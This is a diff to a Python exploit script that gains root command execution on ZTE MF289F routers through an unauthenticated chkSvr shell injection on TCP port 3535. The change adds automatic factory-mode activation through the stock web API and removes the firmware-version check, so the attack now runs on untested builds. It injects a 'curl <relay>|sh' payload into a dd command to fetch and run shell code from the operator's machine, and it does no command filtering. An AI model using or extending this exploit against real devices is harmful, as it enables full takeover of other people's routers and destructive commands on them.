@@ -1,13 +1,16 @@
 #!/usr/bin/env python3
 """Run one command as root on a live ZTE MF289F via chkSvr TCP 3535.
 
-The command runs on the router through the unauthenticated 0xd1 shell injection.
-Its combined stdout/stderr is streamed through a temporary HTTP listener on this
-PC, or optionally through an SSH relay host. Nothing is installed on the
-router or relay.
+If TCP 3535 is closed in normal mode (fac_mode=0), factory mode is enabled
+automatically via the stock web API (CHANGE_MODE) without rebooting.
+The command runs on the router through chkSvr opcode 0xd1, and its combined
+stdout/stderr is streamed through a temporary HTTP listener on this PC, or
+optionally through an SSH relay host. Nothing is installed on the router or
+relay.
 
-Tested on Vodafone DE MF289F Ver.A(T2), CR_VDFDEMF289FV1.0.0B08.
-This helper provides no command filtering: destructive commands remain possible.
+Live-verified on Vodafone DE MF289F Ver.A(T2), CR_VDFDEMF289FV1.0.0B08; other
+builds log a warning and continue. This helper provides no command filtering:
+destructive commands remain possible.
 """
 
 import argparse
@@ -214,8 +217,6 @@ def enable_factory_mode():
 
     wa_inner = goform_get("wa_inner_version")
     cr_version = goform_get("cr_version")
-    if cr_version != "CR_VDFDEMF289FV1.0.0B08":
-        raise ValueError("unsupported stock firmware: " + cr_version)
     rd = goform_get("RD")
     inner = hashlib.md5((wa_inner + cr_version).encode("utf-8")).hexdigest()
     ad = hashlib.md5((inner + rd).encode("utf-8")).hexdigest()
@@ -263,9 +264,14 @@ thread.start()
 print("RELAY_LISTEN=%s:%d" % (relay_ip, HTTP_PORT), file=sys.stderr, flush=True)
 try:
     firmware = read_cr_version_with_auto_factory()
+    fw_text = firmware.decode("ascii", "replace")
+    print("STOCK_FIRMWARE=" + fw_text, file=sys.stderr, flush=True)
     if firmware != b"CR_VDFDEMF289FV1.0.0B08":
-        raise ValueError("unsupported stock firmware: " + firmware.decode("ascii", "replace"))
-    print("STOCK_FIRMWARE=" + firmware.decode("ascii"), file=sys.stderr, flush=True)
+        print(
+            "WARNING: untested stock firmware %s (live-verified only on CR_VDFDEMF289FV1.0.0B08); continuing." % fw_text,
+            file=sys.stderr,
+            flush=True,
+        )
     payload = ("x;curl " + relay_ip + ":" + str(HTTP_PORT) + "|sh;#").encode()
     if len(b"dd if=/dev/mtd6 of=/var/dump.bin bs=" + payload) > 79:
         raise ValueError("exploit payload exceeds chkSvr command buffer")
